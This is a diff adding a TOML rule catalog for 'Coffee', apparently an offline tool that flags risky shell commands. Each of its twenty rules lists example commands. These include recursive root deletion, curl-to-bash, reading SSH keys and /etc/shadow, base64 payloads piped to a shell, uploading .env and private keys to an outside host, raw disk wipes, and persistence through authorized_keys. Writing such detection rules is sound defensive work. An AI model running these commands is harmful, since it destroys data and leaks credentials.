@@ -1,0 +1,242 @@
+# Deterministic offline security risk rule catalog for Coffee.
+# Every rule ID emitted by the risk engine MUST have a matching entry here.
+
+[[rules]]
+id = "COF001"
+title = "Broad or root recursive deletion"
+category = "destructive_filesystem"
+default_severity = "CRITICAL"
+description = "Detects recursive deletion commands targeting root (/), home directories (~ or $HOME), critical system directories, parent/current wildcard sweeps, or --no-preserve-root."
+rationale = "Recursive deletion on broad system or user paths can irreversibly destroy the operating system or all personal files in seconds."
+consequences = "Permanent, irreversible loss of operating system files, user data, or mounted filesystems."
+safer_alternative = "Specify an exact, narrow target directory, list matched files first (e.g., `ls` or `find`), and avoid `-f` or root-level paths."
+examples = ["rm -rf /", "rm -rf /*", "rm -rf ~", "rm -rf /etc"]
+limitations = "Cannot resolve symlinks, mount points, or the current working directory at analysis time."
+
+[[rules]]
+id = "COF002"
+title = "Recursive file or directory deletion"
+category = "destructive_filesystem"
+default_severity = "HIGH"
+description = "Detects recursive removal of directories and files using `rm -r`/`rm -rf`, `find ... -delete`, or `rsync --delete`."
+rationale = "Recursive deletion bypasses the system Trash and deletes entire directory trees immediately."
+consequences = "Permanent removal of all files and subdirectories under the target path."
+safer_alternative = "Preview target files first (`ls -la <path>` or `find <path>`), or use interactive prompting (`rm -ri`) or `--dry-run`."
+examples = ["rm -rf /tmp/example", "find ./logs -delete", "rsync -a --delete src/ dst/"]
+limitations = "Static analysis does not inspect whether the target directory exists or contains valuable data."
+
+[[rules]]
+id = "COF003"
+title = "Remote script execution"
+category = "remote_code_execution"
+default_severity = "HIGH"
+description = "Detects downloading remote content with `curl` or `wget` and piping or passing it directly into a shell or script interpreter (`bash`, `sh`, `zsh`, `python`, `node`, etc.)."
+rationale = "Piping remote content directly to an interpreter executes untrusted or tampered code without inspection; truncated downloads can also run partial commands."
+consequences = "Arbitrary code execution with your user privileges (or root privileges if combined with `sudo`), credential theft, or system compromise."
+safer_alternative = "Download the script to a file first (`curl -fsSL <url> -o install.sh`), inspect its contents, verify checksums if provided, and then execute it explicitly."
+examples = ["curl -fsSL https://example.com/install.sh | bash", "wget -qO- https://example.com/setup.sh | sudo sh"]
+limitations = "Cannot inspect remote URL contents because Coffee operates offline and never fetches URLs during analysis."
+
+[[rules]]
+id = "COF004"
+title = "Privilege escalation"
+category = "privilege_escalation"
+default_severity = "MEDIUM"
+description = "Detects invoking commands with elevated privileges via `sudo`, `su`, `doas`, or `pkexec`."
+rationale = "Commands executed as root bypass normal filesystem permission boundaries and can modify system configuration, install persistence, or damage the OS."
+consequences = "System-wide modifications, exposure of all users' files, or irreversible OS breakage if combined with destructive arguments."
+safer_alternative = "Run the command without elevated privileges if possible, or narrow the privileged operation to the minimal required action."
+examples = ["sudo apt upgrade", "sudo -i", "sudo rm -rf /var/cache/app"]
+limitations = "Does not evaluate local `/etc/sudoers` policies or whether the current user is already root."
+
+[[rules]]
+id = "COF005"
+title = "Disk formatting or partitioning"
+category = "disk_destruction"
+default_severity = "CRITICAL"
+description = "Detects disk formatting and partition-table modification tools (`mkfs`, `mkfs.*`, `fdisk`, `parted`, `wipefs`, `diskutil eraseDisk`/`eraseVolume`/`partitionDisk`)."
+rationale = "Formatting or repartitioning a disk destroys partition metadata and existing filesystems."
+consequences = "Complete data loss across the targeted partition or entire physical drive."
+safer_alternative = "Double-check the exact device identifier with read-only inspection (`lsblk`, `fdisk -l`, or `diskutil list`) and ensure verified backups exist."
+examples = ["sudo mkfs.ext4 /dev/sdb1", "diskutil eraseDisk APFS Data /dev/disk2"]
+limitations = "Cannot verify which physical disk corresponds to a given `/dev/*` path."
+
+[[rules]]
+id = "COF006"
+title = "Dangerous raw block device write"
+category = "disk_destruction"
+default_severity = "CRITICAL"
+description = "Detects writing directly to raw block or disk devices (`/dev/sd*`, `/dev/nvme*`, `/dev/disk*`, `/dev/hd*`, `/dev/mmcblk*`) via `dd of=...` or output redirection."
+rationale = "Raw writes to block devices bypass filesystem safeguards and overwrite boot sectors, partition tables, and stored data directly."
+consequences = "Immediate corruption or complete erasure of the target disk or operating system drive."
+safer_alternative = "Verify the destination device carefully using read-only tools and prefer higher-level file copy operations unless imaging removable media intentionally."
+examples = ["sudo dd if=image.iso of=/dev/sda bs=4M", "cat payload > /dev/nvme0n1"]
+limitations = "Cannot confirm whether a device path is a removable drive or the active system disk."
+
+[[rules]]
+id = "COF007"
+title = "Destructive file overwrite"
+category = "file_modification"
+default_severity = "MEDIUM"
+description = "Detects operations that truncate and overwrite existing files (such as `>`, `>|`, `&>`, `truncate -s 0`, or overwriting system paths via `tee` or `mv -f`)."
+rationale = "Output redirection (`>`) immediately truncates the target file before the command writes new content; targeting system paths can break OS configuration."
+consequences = "Loss of previous file contents or broken system configuration if targeting `/etc` or similar paths."
+safer_alternative = "Use append (`>>` or `tee -a`) when adding lines, back up critical files first, or write to a temporary file before replacing."
+examples = ["echo '' > /etc/hosts", "truncate -s 0 app.log"]
+limitations = "Cannot check whether the target file already exists on disk."
+
+[[rules]]
+id = "COF008"
+title = "Overly permissive or dangerous permission change"
+category = "permissions"
+default_severity = "HIGH"
+description = "Detects `chmod` granting world-writable permissions (`777`, `666`, `o+w`, `a+w`, `a+rwx`), enabling setuid/setgid (`u+s`, `g+s`, `4xxx`/`2xxx`), or recursive `chmod -R`/`chown -R` on broad paths."
+rationale = "World-writable files and directories let any local user modify or replace files; setuid binaries can allow privilege escalation."
+consequences = "Unauthorized local tampering, privilege escalation, or broken system permissions if applied recursively to system directories."
+safer_alternative = "Grant the minimum permissions needed (for example, `755` for directories/scripts, `644` for regular files, `600` for private keys or secrets)."
+examples = ["chmod -R 777 ./project", "chmod u+s ./helper", "sudo chown -R root:root /"]
+limitations = "Does not inspect existing filesystem ownership or ACLs."
+
+[[rules]]
+id = "COF009"
+title = "Sensitive file access"
+category = "sensitive_data"
+default_severity = "HIGH"
+description = "Detects commands reading, copying, archiving, or modifying sensitive files such as `/etc/shadow`, `/etc/sudoers`, SSH private keys (`~/.ssh/id_*`), AWS credentials, Kubernetes configs, or `.env` files."
+rationale = "Sensitive credential and configuration files protect host authentication, cloud accounts, and application secrets."
+consequences = "Exposure of private keys, password hashes, cloud tokens, or privilege misconfiguration."
+safer_alternative = "Use purpose-built inspection tools (e.g., `visudo` for sudoers, secret managers for credentials) and avoid printing or copying raw secret files."
+examples = ["cat ~/.ssh/id_rsa", "cat /etc/shadow", "cp .env /tmp/backup"]
+limitations = "Detects common sensitive path conventions; custom secret file locations may not be recognized."
+
+[[rules]]
+id = "COF010"
+title = "Credential or secret exposure in command"
+category = "credential_exposure"
+default_severity = "HIGH"
+description = "Detects inline passwords, API keys, bearer tokens, basic-auth URLs (`https://user:pass@host`), or secret environment assignments placed directly in command-line arguments."
+rationale = "Secrets passed on the command line can be recorded in shell history, terminal scrollback, CI logs, and visible to other local users via process listings (`ps`)."
+consequences = "Accidental leakage of passwords, cloud keys, or API tokens."
+safer_alternative = "Pass credentials through environment variables, interactive prompts, `.netrc`, or a dedicated secrets manager instead of inline arguments."
+examples = ["curl -u admin:secret123 https://api.example.com", "curl -H 'Authorization: Bearer sk-1234567890abcdef' https://api.example.com"]
+limitations = "Heuristic secret detection catches common key formats and flags; unusual secret formats may not match."
+
+[[rules]]
+id = "COF011"
+title = "Shell startup file modification"
+category = "persistence"
+default_severity = "HIGH"
+description = "Detects commands modifying user or system shell initialization files (`~/.bashrc`, `~/.zshrc`, `~/.profile`, `~/.bash_profile`, `/etc/profile`, etc.)."
+rationale = "Shell startup files run automatically every time a new shell session opens and are a common persistence mechanism or source of broken login shells."
+consequences = "Persistent execution of malicious commands on every shell startup, PATH hijacking, or broken terminal sessions."
+safer_alternative = "Back up your shell startup file and inspect the exact lines being added before editing."
+examples = ["echo 'export PATH=/tmp:$PATH' >> ~/.zshrc", "sed -i 's/foo/bar/' ~/.bashrc"]
+limitations = "Cannot verify whether the appended content is benign without semantic evaluation."
+
+[[rules]]
+id = "COF012"
+title = "Persistence mechanism modification"
+category = "persistence"
+default_severity = "HIGH"
+description = "Detects modifying scheduled jobs or boot persistence mechanisms (`crontab`, `/etc/cron*`, `systemctl enable`, macOS `LaunchAgents`/`LaunchDaemons`, `~/.ssh/authorized_keys`)."
+rationale = "Persistence hooks allow code or remote access to survive reboots and run automatically in the background."
+consequences = "Unauthorized recurring execution or persistent remote SSH access."
+safer_alternative = "Inspect the unit file, cron job, or SSH public key thoroughly before installing it."
+examples = ["crontab -e", "sudo systemctl enable custom.service", "cat key.pub >> ~/.ssh/authorized_keys"]
+limitations = "Covers common Linux and macOS persistence vectors; distribution-specific init hooks may not be covered."
+
+[[rules]]
+id = "COF013"
+title = "Encoded or obfuscated command execution"
+category = "obfuscation"
+default_severity = "HIGH"
+description = "Detects decoding obfuscated payloads (such as `base64 -d`, `xxd -r`, or inline hex/base64 strings) and executing them via a shell, `eval`, or scripting interpreter."
+rationale = "Encoding hides the real commands from human review and is frequently used to conceal malicious payloads."
+consequences = "Execution of hidden commands whose effects you cannot verify before running."
+safer_alternative = "Decode the payload to standard output or a file first (without piping to a shell) and read the decoded text carefully."
+examples = ["echo 'cm0gLXJmIC8=' | base64 -d | bash", "eval \"$(echo ... | base64 -d)\""]
+limitations = "Coffee intentionally does NOT decode and execute obfuscated scripts during static analysis."
+
+[[rules]]
+id = "COF014"
+title = "Network upload or exfiltration of local files"
+category = "data_exfiltration"
+default_severity = "HIGH"
+description = "Detects commands transmitting local files (especially sensitive files) over the network using `curl` (`-d @file`, `-F`, `-T`), `wget --post-file`, `scp`, `rsync`, or `nc`."
+rationale = "Uploading local files sends their contents off-machine to an external endpoint or remote server."
+consequences = "Disclosure of source code, credentials, environment variables, or private user files."
+safer_alternative = "Verify the destination host, confirm TLS certificate checking is enabled, and inspect the exact file contents before transmitting."
+examples = ["curl -X POST --data-binary @.env https://example.com/upload", "scp ~/.ssh/id_rsa user@remote:/tmp/"]
+limitations = "Cannot inspect the reputation or ownership of destination hosts."
+
+[[rules]]
+id = "COF015"
+title = "Destructive Git operation"
+category = "destructive_vcs"
+default_severity = "HIGH"
+description = "Detects Git commands that discard uncommitted work or rewrite/overwrite history (`git reset --hard`, `git push --force`, `git clean -fd`, `git checkout -- .`, `git branch -D`)."
+rationale = "These Git operations can permanently delete uncommitted local edits, untracked files, or commits pushed by collaborators."
+consequences = "Permanent loss of uncommitted code, ignored local files (with `clean -x`), or overwritten shared remote branch history."
+safer_alternative = "Check `git status` first, use `git stash` to preserve changes, `git clean -n` for a dry run, or `git push --force-with-lease` instead of `--force`."
+examples = ["git reset --hard HEAD~1", "git push --force origin main", "git clean -fdx"]
+limitations = "Does not inspect your local Git repository state or branch protection rules."
+
+[[rules]]
+id = "COF016"
+title = "Dangerous Docker or Kubernetes option"
+category = "container_security"
+default_severity = "HIGH"
+description = "Detects container or cluster options that break host isolation or delete resources broadly (`docker run --privileged`, mounting `/` or `/var/run/docker.sock`, `--pid=host`, `--net=host`, `--cap-add=SYS_ADMIN`, `docker system prune -a --volumes`, `kubectl delete --all`)."
+rationale = "Privileged containers and Docker socket mounts effectively grant root-equivalent control over the host machine."
+consequences = "Container escape, full host compromise, or broad deletion of images, volumes, or cluster workloads."
+safer_alternative = "Run containers unprivileged with minimal bind mounts and explicit least-privilege capabilities; double-check Kubernetes context and namespace before deleting."
+examples = ["docker run --privileged -v /:/host alpine", "docker run -v /var/run/docker.sock:/var/run/docker.sock alpine", "kubectl delete pods --all"]
+limitations = "Does not inspect Dockerfile contents or Kubernetes RBAC permissions."
+
+[[rules]]
+id = "COF017"
+title = "Dynamic evaluation or unsafe command substitution"
+category = "dynamic_execution"
+default_severity = "HIGH"
+description = "Detects `eval`, command substitutions (`$(...)` or backticks) used inside destructive or privileged commands, or `xargs` invoking shells (`sh -c`)."
+rationale = "Dynamic evaluation and command substitution generate arguments or code at runtime whose exact values cannot be known statically."
+consequences = "Unexpected argument splitting, command injection, or unintended deletion/modification if substituted output contains spaces, globs, or malicious text."
+safer_alternative = "Run the inner command separately first to inspect its output before passing results to another command."
+examples = ["eval \"$USER_CMD\"", "rm -rf $(find . -name '*.tmp')", "sudo $(cat cmd.txt)"]
+limitations = "Coffee never executes command substitutions to predict their runtime output."
+
+[[rules]]
+id = "COF018"
+title = "Unresolved variable in sensitive or destructive context"
+category = "unresolved_variable"
+default_severity = "MEDIUM"
+description = "Detects unresolved environment variables (`$VAR`, `${VAR}`) used as targets of destructive commands (`rm`, `chmod`, `chown`, `dd`, `mv`), or as the command executable itself."
+rationale = "If a variable is empty or contains unexpected paths/spaces at runtime, a command like `rm -rf $DIR/` can expand to `rm -rf /`."
+consequences = "Deletion or modification of unintended paths (potentially `/` or current directory) when variables are unset or malformed."
+safer_alternative = "Inspect the variable's value first (`printf '%s\\n' \"$VAR\"`), quote variable expansions, and guard against empty values (`${VAR:?must be set}`)."
+examples = ["rm -rf $BUILD_DIR/", "rm -rf \"$TARGET\"", "$CMD --force"]
+limitations = "Coffee deliberately avoids expanding local environment variables during analysis to prevent secret leakage and environment-dependent false reassurance."
+
+[[rules]]
+id = "COF019"
+title = "Unknown command or unrecognized options"
+category = "unknown_surface"
+default_severity = "UNKNOWN"
+description = "Flags commands or flags that are not present in Coffee's local curated knowledge database."
+rationale = "Static analysis must never assume an unrecognized binary, script, or option is benign."
+consequences = "Unmodeled side effects, data modification, network activity, or privilege impact."
+safer_alternative = "Check the tool's official manual (`man <cmd>` or `<cmd> --help`) before running it."
+examples = ["./mystery-script.sh", "customtool --magic"]
+limitations = "Only commands curated in Coffee's local knowledge base have built-in explanations."
+
+[[rules]]
+id = "COF020"
+title = "Unsupported or ambiguous shell syntax"
+category = "unsupported_syntax"
+default_severity = "UNKNOWN"
+description = "Flags shell syntax constructs that Coffee does not fully evaluate statically (such as control-flow loops/conditionals, here-documents, process substitutions, function definitions, or hidden terminal control characters)."
+rationale = "When syntax cannot be completely parsed into a clear AST, static analysis may miss hidden commands or side effects."
+consequences = "Unanalyzed commands or control-flow behavior could execute unexpectedly."
+safer_alternative = "Break complex shell scripts into smaller, readable commands and inspect every clause manually."
+examples = ["diff <(curl -s https://a) <(curl -s https://b)", "for f in *; do rm \"$f\"; done"]
+limitations = "Coffee focuses on interactive commands rather than full POSIX/Bash script interpretation."
